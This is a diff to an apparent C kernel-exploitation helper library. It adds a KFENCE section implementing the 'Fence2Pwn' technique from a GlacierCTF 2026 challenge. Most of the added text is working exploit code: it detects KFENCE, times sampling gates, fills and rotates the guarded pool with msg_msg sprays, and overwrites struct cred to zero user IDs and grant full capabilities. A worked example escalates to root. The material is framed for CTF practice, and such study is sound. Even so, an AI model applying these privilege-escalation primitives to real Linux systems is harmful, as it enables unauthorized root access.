@@ -88,6 +88,12 @@ typedef void (*trigger_fn)(void);
  *                   /sys/kernel/slab/<cache>/order.
  *   SLAB (old):     different metadata; freelist poisoning helpers differ.
  *
+ * CONFIG_KFENCE
+ *   ON : sampled allocations land on guarded pages with a FIFO freelist;
+ *        detect the ~100 ms gate and target the pool (Fence2Pwn) or avoid
+ *        sampled call sites. See the KFENCE section below.
+ *   OFF: normal SLUB behavior.
+ *
  * CONFIG_DEBUG_INFO_BTF
  *   ON : confirm struct offsets (bpftool btf dump file vmlinux).
  *   OFF: verify offsets against the matching vmlinux/headers.
@@ -1707,4 +1713,162 @@ static void bpf_attach_socket_filter(int progfd)
  *   // mount(fuse_argv); open(mountpoint); read() in victim thread blocks.
  *
  * Ref: 2025/BackdoorCTF_2025/Pwn_vibe-kode (FUSE-assisted kmalloc-4k UAF)
+ */
+
+/* ========================================================================== */
+/* KFENCE: sampled guarded allocator (Fence2Pwn / kdream)                      */
+/* ========================================================================== */
+/*
+ * KFENCE (CONFIG_KFENCE) is a sample-based memory-error detector. Every
+ * kfence.sample_interval (default 100 ms) a gate opens and the next slab
+ * allocation from the fast path is served from a dedicated pool of guarded
+ * pages. For an exploit this changes the picture:
+ *
+ *   - sampled objects live on their own page, at a random left/right page
+ *     boundary, surrounded by guard pages + pattern redzones;
+ *     is_kfence_address() is true for them;
+ *   - on free the page is re-protected (kfence_protect), so a plain UAF
+ *     read/write faults unless it goes through the vulnerable driver;
+ *   - the free list is FIFO (free -> list_add_tail, alloc -> head), the
+ *     opposite of SLUB's LIFO, so a UAF slot needs "rotation";
+ *   - at >= 75% pool usage, pressure mode skips allocations that share a
+ *     calltrace hash.
+ *
+ * Pool (defaults): CONFIG_KFENCE_NUM_OBJECTS=255,
+ *   KFENCE_POOL_SIZE = (255 + 1) * 2 * PAGE_SIZE = 2 MiB,
+ *   skip_covered_thresh = 75.
+ *
+ * Why target it: when SLAB_VIRTUAL + RANDOM_KMALLOC_CACHES + hardened/random
+ * freelists block cross-cache, KFENCE objects are real pages outside the
+ * slab-virtual ranges, so a freed kfence object can be reclaimed by another
+ * type (cred / msg_msg) — the "Fence2Pwn" technique.
+ *
+ * Ref: https://ecomaikgolf.com/posts/0020--glacierctf2026-kdream/
+ *      https://docs.kernel.org/dev-tools/kfence.html
+ */
+
+#include <signal.h>
+#include <time.h>
+
+#define KFENCE_NUM_OBJECTS_DEFAULT 255
+#define KFENCE_SAMPLE_INTERVAL_MS  100
+#define KFENCE_SKIP_COVERED_THRESH 75
+
+/* Detect KFENCE: the debugfs stats file exists only when it is enabled. */
+static int kfence_enabled(void)
+{ // open("/sys/kernel/debug/kfence/stats")
+    FILE *f = fopen("/sys/kernel/debug/kfence/stats", "r");
+    if (!f)
+        return 0;
+    fclose(f);
+    return 1;
+}
+
+/* Time a chosen allocating syscall; the slowest samples land inside a KFENCE
+ * gate window (a sampled allocation pays for guard-page setup). In the kdream
+ * writeup the probe is setgid(), which forces a cred allocation. */
+static uint64_t kfence_calibrate(void (*probe)(void), int samples)
+{ // clock_gettime() around probe()
+    uint64_t slowest = 0;
+    struct timespec a, b;
+
+    for (int i = 0; i < samples; i++) {
+        clock_gettime(CLOCK_MONOTONIC, &a);
+        probe();
+        clock_gettime(CLOCK_MONOTONIC, &b);
+        uint64_t dt = (uint64_t)(b.tv_sec - a.tv_sec) * 1000000000ULL
+                    + (uint64_t)(b.tv_nsec - a.tv_nsec);
+        if (dt > slowest)
+            slowest = dt;
+    }
+    return slowest;
+}
+
+/* Example probe: force a cred allocation. setgid() only allocates when the gid
+ * actually changes, so adapt to a permitted setgid/setresgid per target. */
+static void kfence_probe_cred(void)
+{ // setgid()
+    setgid(getgid());
+}
+
+/* Repeating timer that fires inside the predicted gate window. */
+static timer_t kfence_set_timer(int sig)
+{ // timer_create(CLOCK_MONOTONIC, SIGEV_SIGNAL) + timer_settime()
+    struct sigevent sev = {0};
+    struct itimerspec its = {0};
+    timer_t t;
+
+    sev.sigev_notify = SIGEV_SIGNAL;
+    sev.sigev_signo = sig;
+    if (timer_create(CLOCK_MONOTONIC, &sev, &t) < 0)
+        die("timer_create");
+
+    its.it_interval.tv_nsec = KFENCE_SAMPLE_INTERVAL_MS * 1000000ULL;
+    its.it_value = its.it_interval;
+    if (timer_settime(t, 0, &its, NULL) < 0)
+        die("timer_settime");
+    return t;
+}
+
+/* Fill the KFENCE pool toward the 75% pressure threshold.
+ * msg64: alloc_size 0x40 -> kmalloc-64 msg_msg, sampled while the gate is on. */
+static void kfence_fill_pool(int qid, int count)
+{ // msgsnd()
+    for (int i = 0; i < count; i++)
+        kmalloc_msg_msg(qid, 0x40, i + 1, 'A');
+}
+
+/* FIFO rotation: freed objects are queued at the tail and reused from the
+ * head. Each alloc+free cycle moves one entry from head to tail, so rotating
+ * `ahead` times brings a target freed slot to the head. The alloc/free pair
+ * must itself be sampled to move the KFENCE queue (not the SLUB queue). */
+static void kfence_rotate_slot(int qid, int ahead)
+{ // msgsnd() + msgrcv()
+    for (int i = 0; i < ahead; i++) {
+        uint64_t tag;
+        kmalloc_msg_msg(qid, 0x40, 0x1000 + i, 'R');               // alloc -> head
+        (void)read_msg_msg(qid, 0x1000 + i, &tag, sizeof(tag));    // free -> tail
+    }
+}
+
+/* struct cred, modern kernel (atomic_long_t usage = 8 bytes). Verify offsets
+ * against the target vmlinux: uid/gid/suid/sgid/euid/egid/fsuid/fsgid then
+ * cap_inheritable/permitted/effective/bset/ambient. */
+static void kfence_overwrite_cred(kwrite_fn kwrite, size_t base)
+{
+    static const uint32_t id_offsets[] = {8, 12, 16, 20, 24, 28, 32, 36};
+    static const uint32_t cap_offsets[] = {48, 56, 64, 72, 80};
+    uint32_t zero = 0;
+    uint64_t full = ~0ULL;
+
+    for (size_t i = 0; i < sizeof(id_offsets) / sizeof(id_offsets[0]); i++)
+        kwrite(base + id_offsets[i], &zero, sizeof(zero));
+    for (size_t i = 0; i < sizeof(cap_offsets) / sizeof(cap_offsets[0]); i++)
+        kwrite(base + cap_offsets[i], &full, sizeof(full));
+}
+
+/* Example — Fence2Pwn (GlacierCTF 2026 kdream):
+ *
+ *   if (!kfence_enabled())
+ *       // no KFENCE: use the normal SLUB sections
+ *
+ *   uint64_t win = kfence_calibrate(kfence_probe_cred, 0x1000); // gate timing
+ *   timer_t tick = kfence_set_timer(SIGRTMIN);                  // hit window
+ *
+ *   int qid = make_msg_queue();
+ *   kfence_fill_pool(qid, 0x7f);          // ~75% -> pressure mode
+ *
+ *   // Free the vulnerable 4K object (UAF); it enters the KFENCE FIFO.
+ *   // Rotate so the UAF slot is at the head, then, inside a gate window,
+ *   // spray creds (setuid/setgid) so one lands in the UAF slot:
+ *   kfence_rotate_slot(qid, ahead);
+ *
+ *   // Use the dangling driver write to zero IDs and set capabilities:
+ *   kfence_overwrite_cred(kwrite, cred_base);
+ *   // now euid == 0 and caps are full -> read /flag.txt
+ *
+ * Ref: https://ecomaikgolf.com/posts/0020--glacierctf2026-kdream/
+ *      https://docs.kernel.org/dev-tools/kfence.html
+ * Note: exact rotation counts and gate timing are challenge-specific; confirm
+ * with /sys/kernel/debug/kfence/objects and the kfence.sample_interval param.
  */
